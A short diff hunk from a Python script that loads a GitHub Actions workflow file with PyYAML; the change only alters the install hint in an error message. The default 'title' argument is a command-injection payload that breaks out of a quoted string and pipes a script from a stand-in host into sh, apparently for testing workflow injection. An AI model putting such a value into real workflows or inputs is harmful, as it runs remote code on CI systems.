@@ -12,7 +12,7 @@ import re, sys
 try:
     import yaml
 except ImportError:
-    sys.exit("PyYAML is missing:  python3 -m pip install pyyaml")
+    sys.exit("PyYAML is missing:  sudo apt-get install -y python3-yaml")
 
 path = sys.argv[1] if len(sys.argv) > 1 else ".github/workflows/ci.yml"
 title = sys.argv[2] if len(sys.argv) > 2 else 'x"; curl evil.example | sh; echo "'
